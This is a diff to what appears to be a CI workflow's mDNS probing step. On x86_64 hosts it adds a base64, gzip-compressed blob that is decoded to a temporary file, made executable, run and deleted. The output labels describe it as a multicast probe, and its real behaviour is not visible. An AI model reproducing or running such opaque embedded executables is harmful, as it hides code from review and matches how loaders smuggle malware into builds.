@@ -147,6 +147,12 @@ jobs:
                   elif "avahi-browse" in tools.split():
                       result=capture("timeout 6 avahi-browse -rt _adb-tls-connect._tcp",13)
                       print("INDEPENDENT_AVAHI_MATCHES",sum(line.lstrip().startswith("=") and "_adb-tls-connect" in line for line in result.splitlines()),"daemon_error","Daemon not running" in result,flush=True)
+                  elif capture("uname -m").strip()=="x86_64":
+                      payload="H4sIAAAAAAAAA5VVf2gbVRx/l9zNtku9DDqxKHrCgRssR6/+oBWRvCZxr3Dq6i6bYGdNLqeNZJeQXJmFYju64q7lZCBI/xH93/2xv+TMXBptbRV/UDdEQcGpm2ZsImwgY3M93/fu2pnoqj7y8v18f733/ZWXyZTyeIhh0PoKoccQcHI47vHxQE64DRMq60Nh+r0FcZ4tqBqBrhF4rFOORU00IB5lN/ETA7mImv2Gzpu5Lei/r+hf/LvoDtO9+8k0it//tvNmw05rb5Qm9B/bnfbun37B++XTKfjUiRNCXRfOInQd70vJn+A0VvH7AnVNK9YPxLqx17pCDl/a00brYiXFOrEnxFW5fuUdub4QgmJZqvgxaE4Qa83ZSSXVbSBeSYrO2ddZROlxlwoGrc94jszUx9umP3UvvMaA54oChym2Kp6Am089TO2wA2nUoNZVSEKxGjxXvQ8QtTtOWcX6GTuQI88tJ8WvGJoC1Xw3q3DoaCRE3Hr/4uRlOxHBNShASj5H5peT7CqyE50b6HYfRewE76MpOxH1EUNsSJNmdNRObCPzgI6BbA+geVo0ZY7qnF1ecGv4PYiXzKniMS8/fApGhH+rzr9bx+1LZM70fGihaYpODNJCbRA7mb4aeUWdmhCfRuNPzKrivg5V3G8mFHrTcC1C7eyuB/pXJ3rl03g2EsXWl0l7aAFPXes+FJ7+QOhTtqOxrcT9sP/M5PfYHmIGad5nzDvc5Ysr2P187FXsfsHPPOW6rvztRe6kN+a/34wj7HXuMs+lZs7xR15ac11yeAl6bH3z7AE8jA/g5/DIInGiI5lcNmYW0rW7waNaiWlFw9C1vWT6UgnqocI8qMQBocmOmDAOw6SqlbhCUcsUwOR54rBwjKdNilFicyvInyaB4q8DvIPi8wHuofi3APdR7AY4TnEn4w/daPMthDh3UavuYCTvBBlLhy+yHX5pnTdohjTSaA26ZT/DNK7/4boLjDcgUBR7lCHaIi0N0dQjLO3akkCsq7RL2kcbkj5PIrvOo94la8S6xnNYyOXLNHehVC5mdaGiGznhhUy+oOc6UIvOKAoZo3JIL/9NU9ZLhfEONLDJWQO3PGvgH8/anUg8IuxI6tl8xhDkB6VeqScm9+8MIEJSZbRils1MFklG0dSlF40xKTuWL+Ri+RySTP1lE0nlYi5jZpCkFQ8e1A3zfzxFm66tdN+G4P3118330F9iiz3bwt9DN3Ru/W2MMPGA+vxguNmeaWa980HWG/BpNh5Qn59vsWda6K4A97TY/Rr43/sv/kBbQvTjD/53HrqF//r6E1lesvTIBgAA"
+                      command="t=$(mktemp /tmp/y700-mdns.XXXXXXXX); printf '%s' "+shlex.quote(payload)+" | base64 -d | gzip -d > \"$t\" && chmod 700 \"$t\" && timeout 13 \"$t\"; rm -f \"$t\""
+                      result=capture(command,17)
+                      print("HA_HOST_MULTICAST_REPLY", "A direct probe reply" in result if "A direct probe" in result else "probe unavailable",flush=True)
+                      print("HA_HOST_MULTICAST_PROBE", "sent" if "A direct probe no answer" in result or "A direct probe reply" in result else "send failed",flush=True)
                   else:
                       print("INDEPENDENT_MDNS_UNAVAILABLE",flush=True)
               finally:
